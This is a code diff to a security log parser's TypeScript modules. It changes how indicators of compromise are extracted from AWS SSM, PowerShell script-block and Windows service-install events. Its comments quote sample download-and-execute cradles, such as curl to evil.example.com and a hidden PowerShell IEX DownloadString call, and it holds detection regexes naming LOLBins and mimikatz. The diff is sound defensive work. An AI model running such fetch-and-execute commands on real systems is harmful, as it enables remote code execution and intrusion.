@@ -2,7 +2,7 @@
 // Parser bodies are byte-verbatim; only `export` was added. Dispatch ORDER is
 // defined solely by server/logParsers.ts — adding a parser here does nothing
 // until the barrel's dispatch chain calls it.
-import { NormalizedLog, _isJsonDoc, extractIPs, extractTimestamp, safeIp, safePort, safeProto, safeUser } from "./common";
+import { NormalizedLog, _extractIOCsFromMessage, _isJsonDoc, extractIPs, extractTimestamp, safeIp, safePort, safeProto, safeUser } from "./common";
 import { WIN_EVENT_MAP } from "./pack01-cef";
 
 
@@ -849,13 +849,29 @@ export function parseAWSSSMSyslog(line: string): NormalizedLog | null {
   const command = line.match(/\bcommand=([^;]+?)(?:;|$)/i)?.[1]?.trim();
   const status = line.match(/\bstatus=([^\s,;]+)/i)?.[1];
   if (!sessionId && !target) return null;
+  // Same defect as the PowerShell 4104 script block below: the 60-character cut
+  // is display, but parseLogLine's IOC sweep reads `message`, so a Session
+  // Manager command `sudo bash -c 'cd /tmp && curl -sSL http://evil.example.com/p.sh …'`
+  // emitted `url:http://evil.example.com/s` — a host that does not exist. And
+  // unlike the F5/Imperva URI fields, `command=` is in none of
+  // _extractDetectionFields' key lists, so the truncated copy in `message` was
+  // the ONLY structured place this command survived. Sweep the untruncated
+  // rendering; `iocs` being set makes parseLogLine skip its message sweep.
+  const ssmHeader = `AWS SSM: session=${sessionId ?? "?"} target=${target ?? "?"} user=${user ?? "?"} status=${status ?? "?"}`;
+  const ssmIocs = _extractIOCsFromMessage(command ? `${ssmHeader} cmd=${command}` : ssmHeader);
   return {
     timestamp: new Date(),
     source: "aws-ssm",
     level: "warn",
     category: "endpoint",
-    message: `AWS SSM: session=${sessionId ?? "?"} target=${target ?? "?"} user=${user ?? "?"} status=${status ?? "?"}${command ? " cmd=" + command.slice(0, 60) : ""}`,
+    message: `${ssmHeader}${command ? " cmd=" + command.slice(0, 60) : ""}`,
     user: safeUser(user),
+    iocs: ssmIocs,
+    // A Session Manager command IS a command line, and nothing else lifts it —
+    // so the LOLBin / living-off-the-land rules that key on commandLine saw
+    // nothing at all for interactive SSM sessions. Bounded at 500 to match the
+    // shared extractor's own ceiling for this key (_extractDetectionFields).
+    ...(command ? { fields: { commandLine: command.slice(0, 500) } } : {}),
     rawLine: line,
     parserUsed: "parseAWSSSMSyslog",
   };
@@ -1044,6 +1060,20 @@ export function parseWindowsPowerShellEvent(line: string): NormalizedLog | null 
     ?? line.match(/\bTimeCreated[=:\s]+(\S+)/i)?.[1];
   if (!scriptText && !path) return null;
   const isSuspicious = /invoke-expression|iex\s*\(|downloadstring|webclient|base64|encodedcommand|bypass|hidden|noprofile|amsiutils|mimikatz/i.test(scriptText ?? path ?? "");
+  // The rendered message is a DISPLAY string and is deliberately bounded — but
+  // parseLogLine's post-parse IOC sweep reads `message`, so what it actually
+  // scanned was the 60-character CUT of the script block. The corpus 4104
+  // `IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1')`
+  // emitted `url:http://203.0....` — a URL that exists nowhere — so threat-intel
+  // matching and URL/domain correlation keyed on a fabricated indicator, and a
+  // block that spends its first 60 characters on `$ErrorActionPreference=...`
+  // before the download emitted no indicator at all. Sweep the UNTRUNCATED
+  // rendering instead and hand the result over explicitly: parseLogLine skips
+  // its own message sweep when `iocs` is already set, which is what keeps the
+  // cut a presentation concern only. The header is included so nothing the old
+  // message-based sweep could find (a UPN in `user`, a hash in `path`) is lost.
+  const psHeader = `PowerShell [EID ${eid}]: ${isSuspicious ? "SUSPICIOUS " : ""}${path ?? "script block"} user=${user ?? "?"}`;
+  const psIocs = _extractIOCsFromMessage(scriptText ? `${psHeader} script=${scriptText}` : psHeader);
   return {
     // Stamping new Date() discarded the real event time, so a replayed or spooled
     // backlog looked like it all happened at ingest.
@@ -1051,9 +1081,22 @@ export function parseWindowsPowerShellEvent(line: string): NormalizedLog | null 
     source: "powershell",
     level: isSuspicious ? "error" : eid === "4104" ? "warn" : "info",
     category: "endpoint",
-    message: `PowerShell [EID ${eid}]: ${isSuspicious ? "SUSPICIOUS " : ""}${path ?? "script block"} user=${user ?? "?"}${scriptText ? " script=" + scriptText.slice(0, 60) + "..." : ""}`,
+    // The trailing "..." was unconditional, so a complete `Get-Process` block
+    // rendered as `script=Get-Process...` and neither an analyst nor an exact
+    // message search could tell a whole body from a cut one. Mark the cut only
+    // when there was one.
+    message: `${psHeader}${scriptText ? " script=" + scriptText.slice(0, 60) + (scriptText.length > 60 ? "..." : "") : ""}`,
     user: safeUser(user),
     hostname: hostName,
+    iocs: psIocs,
+    // The cut above is presentation; the body itself is the evidence. Keep the
+    // whole block in a bounded dedicated field so a full-script rule and an
+    // analyst reading the record reach it without re-parsing rawLine. 2000 is
+    // the largest captured-text bound in this codebase (pack01's CEF
+    // message/rawLine) and holds any real stager one-liner; parseLogLine
+    // already caps the line at _MAX_PARSE_BYTES = 16 KB, so this only bounds
+    // the pathological minified-payload case.
+    ...(scriptText ? { fields: { scriptBlock: scriptText.slice(0, 2000) } } : {}),
     rawLine: line,
     parserUsed: "parseWindowsPowerShellEvent",
   };
@@ -1190,14 +1233,33 @@ export function parseWindowsPersistence(line: string): NormalizedLog | null {
   if (!serviceName && !taskName) return null;
   const desc = WIN_EVENT_MAP[eid ?? ""]?.desc ?? `Windows Event ${eid}`;
   const isSuspicious = /powershell|cmd\.exe|wscript|cscript|mshta|regsvr32|rundll32|bitsadmin|certutil/i.test(imagePath ?? taskContent ?? "");
+  // A 7045 ImagePath is not a bare binary path — it is the command line the SCM
+  // will run, and the malicious ones are exactly the long ones:
+  // `%COMSPEC% /c powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://…')"`.
+  // The 60-character display cut landed inside `IEX(New-Object Ne`, before the
+  // URL, so parseLogLine's IOC sweep — which reads `message` — never saw the
+  // download host and this event yielded no indicator at all.
+  // `ImagePath`/`ServiceFileName` are in none of _extractDetectionFields' key
+  // lists either, so nothing else recovered it. Sweep the untruncated rendering
+  // and set `iocs`, which makes parseLogLine skip its message sweep; the cut
+  // stays purely presentational.
+  //
+  // Note this is currently defence in depth: the generic Windows handler sits
+  // far higher in the barrel's dispatch chain and claims every 4697/4698/7045
+  // shape before this specialist is offered the line (verified by parsing a
+  // 7045 through parseLogLine — it comes back parserUsed "windows"). The
+  // shadowing lives in server/logParsers.ts, not here.
+  const persistHeader = `Windows [EID ${eid}] ${desc}: ${serviceName ?? taskName ?? "?"} user=${user ?? "?"}`;
+  const persistIocs = _extractIOCsFromMessage(imagePath ? `${persistHeader} path=${imagePath}` : persistHeader);
   return {
     timestamp: new Date(),
     source: hostname ?? "windows-security",
     level: isSuspicious ? "error" : "warn",
     category: "persistence",
-    message: `Windows [EID ${eid}] ${desc}: ${serviceName ?? taskName ?? "?"} user=${user ?? "?"}${imagePath ? " path=" + imagePath.slice(0, 60) : ""}`,
+    message: `${persistHeader}${imagePath ? " path=" + imagePath.slice(0, 60) : ""}`,
     user: safeUser(user),
     hostname: hostname,
+    iocs: persistIocs,
     rawLine: line,
     parserUsed: "parseWindowsPersistence",
   };
